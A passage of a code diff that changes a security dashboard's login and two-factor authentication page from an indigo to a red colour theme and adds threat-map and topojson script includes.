-        <label style="font-size:11px;font-weight:600;color:var(--t3,#64748b);text-transform:uppercase;letter-spacing:0.05em;display:block;margin-bottom:6px">Username</label>
+        <label style="font-size:11px;font-weight:600;color:var(--t3,#8a8a8a);text-transform:uppercase;letter-spacing:0.05em;display:block;margin-bottom:6px">Username</label>
         <input id="login-user" type="text" autocomplete="username" value="admin"
-          style="width:100%;box-sizing:border-box;background:var(--surface2,#1a1d27);border:1px solid var(--border,rgba(255,255,255,0.07));border-radius:8px;padding:10px 12px;font-size:13px;color:var(--t1,#f1f5f9);outline:none"
+          style="width:100%;box-sizing:border-box;background:var(--surface2,#1a1a1a);border:1px solid var(--border,rgba(255,82,82,0.07));border-radius:8px;padding:10px 12px;font-size:13px;color:var(--t1,#ffffff);outline:none"
           onkeydown="if(event.key==='Enter')doLogin()">
       </div>
       <div style="margin-bottom:20px">
-        <label style="font-size:11px;font-weight:600;color:var(--t3,#64748b);text-transform:uppercase;letter-spacing:0.05em;display:block;margin-bottom:6px">Password</label>
+        <label style="font-size:11px;font-weight:600;color:var(--t3,#8a8a8a);text-transform:uppercase;letter-spacing:0.05em;display:block;margin-bottom:6px">Password</label>
         <input id="login-pass" type="password" autocomplete="current-password"
-          style="width:100%;box-sizing:border-box;background:var(--surface2,#1a1d27);border:1px solid var(--border,rgba(255,255,255,0.07));border-radius:8px;padding:10px 12px;font-size:13px;color:var(--t1,#f1f5f9);outline:none"
+          style="width:100%;box-sizing:border-box;background:var(--surface2,#1a1a1a);border:1px solid var(--border,rgba(255,82,82,0.07));border-radius:8px;padding:10px 12px;font-size:13px;color:var(--t1,#ffffff);outline:none"
           onkeydown="if(event.key==='Enter')doLogin()">
       </div>
       <button onclick="doLogin()" id="login-btn" style="
-        width:100%;padding:11px;background:linear-gradient(135deg,#6366f1,#4f46e5);
-        border:none;border-radius:8px;font-size:13px;font-weight:700;color:#fff;cursor:pointer;
+        width:100%;padding:11px;background:linear-gradient(135deg,#e53935,#b71c1c);
+        border:none;border-radius:8px;font-size:13px;font-weight:700;color:#ffffff;cursor:pointer;
         transition:opacity 0.15s;
       ">Sign In</button>
     </div>
@@ -1069,38 +1087,41 @@
     <div id="login-step-otp" style="display:none">
       <div style="text-align:center;margin-bottom:20px">
         <div style="font-size:28px;margin-bottom:8px">🔐</div>
-        <div style="font-size:14px;font-weight:600;color:var(--t1,#f1f5f9)">Two-Factor Authentication</div>
-        <div style="font-size:11px;color:var(--t3,#64748b);margin-top:4px">Enter the 6-digit code from your authenticator app</div>
+        <div style="font-size:14px;font-weight:600;color:var(--t1,#ffffff)">Two-Factor Authentication</div>
+        <div style="font-size:11px;color:var(--t3,#8a8a8a);margin-top:4px">Enter the 6-digit code from your authenticator app</div>
       </div>
       <div style="margin-bottom:20px">
         <input id="login-otp" type="text" inputmode="numeric" pattern="[0-9]{6}" maxlength="6"
           placeholder="000000" autocomplete="one-time-code"
-          style="width:100%;box-sizing:border-box;background:var(--surface2,#1a1d27);border:1px solid var(--border,rgba(255,255,255,0.07));border-radius:8px;padding:12px;font-size:22px;font-weight:700;color:var(--t1,#f1f5f9);text-align:center;letter-spacing:8px;outline:none"
+          style="width:100%;box-sizing:border-box;background:var(--surface2,#1a1a1a);border:1px solid var(--border,rgba(255,82,82,0.07));border-radius:8px;padding:12px;font-size:22px;font-weight:700;color:var(--t1,#ffffff);text-align:center;letter-spacing:8px;outline:none"
           oninput="this.value=this.value.replace(/\D/g,'')"
           onkeydown="if(event.key==='Enter')doLoginOTP()">
       </div>
       <button onclick="doLoginOTP()" id="otp-btn" style="
-        width:100%;padding:11px;background:linear-gradient(135deg,#6366f1,#4f46e5);
-        border:none;border-radius:8px;font-size:13px;font-weight:700;color:#fff;cursor:pointer;
+        width:100%;padding:11px;background:linear-gradient(135deg,#e53935,#b71c1c);
+        border:none;border-radius:8px;font-size:13px;font-weight:700;color:#ffffff;cursor:pointer;
       ">Verify Code</button>
       <button onclick="resetLoginStep()" style="
         width:100%;margin-top:8px;padding:9px;background:transparent;
-        border:1px solid var(--border,rgba(255,255,255,0.07));border-radius:8px;
-        font-size:12px;color:var(--t3,#64748b);cursor:pointer;
+        border:1px solid var(--border,rgba(255,82,82,0.07));border-radius:8px;
+        font-size:12px;color:var(--t3,#8a8a8a);cursor:pointer;
       ">← Back</button>
     </div>
 
-    <div id="login-error" style="display:none;margin-top:14px;background:rgba(244,63,94,0.12);border:1px solid rgba(244,63,94,0.3);border-radius:8px;padding:9px 12px;font-size:12px;color:#fda4af;text-align:center"></div>
+    <div id="login-error" style="display:none;margin-top:14px;background:rgba(229,57,53,0.12);border:1px solid rgba(229,57,53,0.3);border-radius:8px;padding:9px 12px;font-size:12px;color:#ffcdd2;text-align:center"></div>
   </div>
 </div>
 
-<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js" defer></script>
 <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.0/dist/chart.umd.min.js" defer></script>
 <script src="https://cdn.socket.io/4.7.2/socket.io.min.js" defer></script>
-<script src="/static/js/app.js?v=21" defer></script>
-<script src="/static/js/intel.js?v=20" defer></script>
-<script src="/static/js/behavior.js?v=21" defer></script>
-<script src="/static/js/twin.js?v=22" defer></script>
-<script src="/static/js/soc.js?v=23" defer></script>
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js" defer></script>
+<script src="https://cdn.jsdelivr.net/npm/topojson-client@3/dist/topojson-client.min.js" defer></script>
+<script src="/static/js/threatmap-data.js?v=3" defer></script>
+<script src="/static/js/threatmap.js?v=3" defer></script>
+<script src="/static/js/app.js?v=23" defer></script>
+<script src="/static/js/intel.js?v=21" defer></script>
+<script src="/static/js/behavior.js?v=22" defer></script>
+<script src="/static/js/twin.js?v=23" defer></script>
+<script src="/static/js/soc.js?v=24" defer></script>
 </body>
 </html>
